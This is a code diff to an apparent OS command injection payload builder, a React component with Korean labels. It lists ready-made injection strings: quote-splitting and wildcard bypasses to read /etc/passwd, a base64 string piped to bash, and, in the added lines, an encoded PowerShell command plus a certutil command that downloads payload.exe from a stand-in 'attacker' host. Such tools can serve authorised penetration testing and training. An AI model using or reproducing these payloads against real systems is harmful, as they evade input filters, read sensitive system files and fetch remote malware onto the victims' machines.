@@ -31,6 +31,8 @@ export function OsCommandInjectionBuilder() {
     { label: "블랙리스트 문자 우회 (따옴표 분할)", code: "c'a't /etc/passwd" },
     { label: '대소문자/와일드카드 우회', code: '/???/??t /etc/passwd' },
     { label: 'Base64 인코딩 후 디코딩 실행', code: 'echo Y2F0IC9ldGMvcGFzc3dk | base64 -d | bash' },
+    { label: 'PowerShell EncodedCommand (Windows)', code: 'powershell.exe -EncodedCommand SQBFAFgAIAAnAGkAZAAnAA==' },
+    { label: 'certutil 다운로드 (Windows LOLBin)', code: 'certutil -urlcache -split -f http://attacker/payload.exe payload.exe' },
   ]
 
   return (
